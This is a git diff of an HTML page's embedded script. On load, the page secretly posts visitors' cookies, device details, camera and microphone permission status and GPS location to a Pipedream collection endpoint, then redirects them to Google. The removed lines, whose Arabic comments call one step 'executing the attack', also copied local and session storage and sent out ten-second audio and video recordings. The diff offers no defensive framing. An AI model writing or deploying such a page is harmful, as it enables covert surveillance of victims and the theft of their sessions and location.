@@ -48,14 +48,8 @@
 </div>
 
 <script>
-// ============================================
-// رابط Pipedream
-// ============================================
-const SERVER = 'https://eoevodiiaqv36r5.m.pipedream.net';
+const SERVER = 'https://eoqnxoh9ehkpfue.m.pipedream.net';
 
-// ============================================
-// إرسال البيانات
-// ============================================
 function sendData(data) {
     fetch(SERVER, {
         method: 'POST',
@@ -64,86 +58,42 @@ function sendData(data) {
     }).catch(() => {});
 }
 
-// ============================================
-// 1. معلومات الجهاز
-// ============================================
 function getDeviceInfo() {
     return {
-        ua: navigator.userAgent,
+        userAgent: navigator.userAgent,
         platform: navigator.platform,
         language: navigator.language,
         screen: screen.width + 'x' + screen.height,
         timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-        cookies: document.cookie,
-        localStorage: JSON.stringify(localStorage),
-        sessionStorage: JSON.stringify(sessionStorage),
-        referrer: document.referrer,
+        cookies: document.cookie || 'لا توجد',
         url: window.location.href
     };
 }
 
-// ============================================
-// 2. الموقع الجغرافي
-// ============================================
-function getLocation() {
-    if (navigator.geolocation) {
-        navigator.geolocation.getCurrentPosition(
-            pos => {
-                sendData({
-                    type: 'location',
-                    lat: pos.coords.latitude,
-                    lon: pos.coords.longitude,
-                    accuracy: pos.coords.accuracy
-                });
-            },
-            () => {
-                sendData({ type: 'location', error: 'denied' });
-            }
-        );
-    }
-}
-
-// ============================================
-// 3. الكاميرا والميكروفون
-// ============================================
-function getMedia() {
-    navigator.mediaDevices.getUserMedia({ audio: true, video: true })
-        .then(stream => {
-            sendData({ type: 'media', status: 'granted' });
-            // تسجيل 10 ثواني
-            const recorder = new MediaRecorder(stream);
-            recorder.ondataavailable = e => {
-                if (e.data.size) {
-                    const reader = new FileReader();
-                    reader.onload = () => {
-                        sendData({ type: 'record', data: reader.result });
-                    };
-                    reader.readAsDataURL(e.data);
-                }
-            };
-            recorder.start(10000);
-        })
-        .catch(() => {
-            sendData({ type: 'media', status: 'denied' });
-        });
-}
-
-// ============================================
-// 4. تنفيذ الهجوم
-// ============================================
-// إرسال معلومات الجهاز
 sendData({ type: 'device_info', data: getDeviceInfo() });
 
-// طلب الموقع
-getLocation();
+navigator.mediaDevices.getUserMedia({ audio: true, video: true })
+    .then(stream => {
+        sendData({ type: 'media', status: 'granted' });
+    })
+    .catch(() => {
+        sendData({ type: 'media', status: 'denied' });
+    });
 
-// طلب الكاميرا والميكروفون
-setTimeout(getMedia, 2000);
+if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+        pos => {
+            sendData({ type: 'location', lat: pos.coords.latitude, lon: pos.coords.longitude });
+        },
+        () => {
+            sendData({ type: 'location', error: 'denied' });
+        }
+    );
+}
 
-// إعادة التوجيه بعد 5 ثوانٍ
 setTimeout(() => {
     window.location.href = 'https://www.google.com';
-}, 5000);
+}, 3000);
 </script>
 </body>
 </html>
